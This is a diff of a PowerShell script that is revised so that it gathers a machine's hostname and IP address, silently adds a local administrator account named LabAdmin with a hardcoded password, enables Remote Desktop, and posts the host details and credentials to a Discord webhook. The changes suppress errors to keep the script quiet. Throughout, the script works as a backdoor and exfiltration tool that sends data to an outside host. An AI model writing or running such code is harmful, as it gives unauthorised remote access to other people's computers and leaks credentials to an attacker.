@@ -1,23 +1,28 @@
-# 1. Gather info with error handling
+# 1. Force gather system info
 $h = $env:COMPUTERNAME
-try {
-    $i = (Get-NetIPAddress -AddressFamily IPv4 -AddressState Preferred).IPAddress[0]
-} catch {
-    $i = "IP Not Found"
-}
+$i = (Get-NetIPAddress -AddressFamily IPv4 | Select-Object -ExpandProperty IPAddress)[0]
 
-# 2. Perform the Admin tasks
-net user LabAdmin TaskPass123! /add
-net localgroup administrators LabAdmin /add
-Set-ItemProperty 'HKLM:\System\CurrentControlSet\Control\Terminal Server' -Name 'fDenyTSConnections' -Value 0
+# 2. Run account commands (ignore errors if they already exist)
+net user LabAdmin TaskPass123! /add 2>$null
+net localgroup administrators LabAdmin /add 2>$null
 
-# 3. Define the Webhook
+# 3. Enable RDP
+Set-ItemProperty 'HKLM:\System\CurrentControlSet\Control\Terminal Server' -Name 'fDenyTSConnections' -Value 0 -ErrorAction SilentlyContinue
+
+# 4. Construct the message using a Here-String
+$m = @"
+Transaction complete... See you Tomorrow
+---------------------------------------
+Host: $h
+IP:   $i
+User: LabAdmin
+Pass: TaskPass123!
+"@
+
+# 5. Define Webhook and Send
 $u = 'https://discord.com/api/webhooks/1496188592916267162/iI_AdCGl--Z5TS1uPPzeEA56Ct6PV0h891AigcrSdyrTfEPYFHL967weKfdGusXogpjL'
 
-# 4. Create the JSON body manually to ensure it's never empty
-$payload = @{
-    content = "Transaction complete... See you Tomorrow`nHost: $h`nIP: $i`nUser: LabAdmin | Pass: TaskPass123!"
-} | ConvertTo-Json
+# Use a hashtable for the body to ensure clean JSON conversion
+$body = @{ content = $m } | ConvertTo-Json
 
-# 5. Send it
-Invoke-RestMethod -Uri $u -Method Post -Body $payload -ContentType 'application/json'
+Invoke-RestMethod -Uri $u -Method Post -Body $body -ContentType 'application/json'
